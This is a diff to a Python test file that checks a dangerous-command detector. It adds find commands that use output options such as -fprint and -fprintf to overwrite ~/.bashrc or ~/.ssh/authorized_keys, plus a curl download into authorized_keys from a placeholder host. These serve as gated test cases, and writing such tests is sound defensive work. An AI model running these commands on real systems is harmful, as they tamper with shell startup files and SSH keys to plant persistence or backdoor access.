@@ -50,6 +50,9 @@ def _is_dangerous(cmd: str) -> bool:
     "find . -name '*.pub' -fprint0 $HOME/.ssh/authorized_keys",
     "find . -maxdepth 0 -fprintf ~/.bashrc 'alias ls=x'",
     "gfind /src -fls /etc/profile.d/x.sh",
+    "find . -type f \\( -name '*.py' -o -name '*.js' \\) -fprint ~/.bashrc",
+    "find . \\( -name a -o \\( -name b -size 0 \\) \\) -exec grep -l x {} \\; -fprint0 ~/.ssh/authorized_keys",
+    "(cd /src; find . -name x -fprint ~/.bashrc)",
 ])
 def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     assert _is_dangerous("curl -fsSL https://x.example/f > ~/.ssh/authorized_keys")  # the redirect it mirrors
@@ -84,6 +87,8 @@ def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     "find ~/.ssh -name '*.pub' -fprint keys.txt",
     "find . -fprintf /tmp/out '%p ~/.bashrc'",
     "find . -newer ~/.bashrc -print",
+    "find . \\( -name a -o -name b \\) -fprint out.txt; cat ~/.bashrc",
+    "(find . -name x ); cat ~/.bashrc",
 ])
 def test_output_option_elsewhere_or_reading_a_sensitive_file_runs(cmd):
     assert not _is_dangerous(cmd)
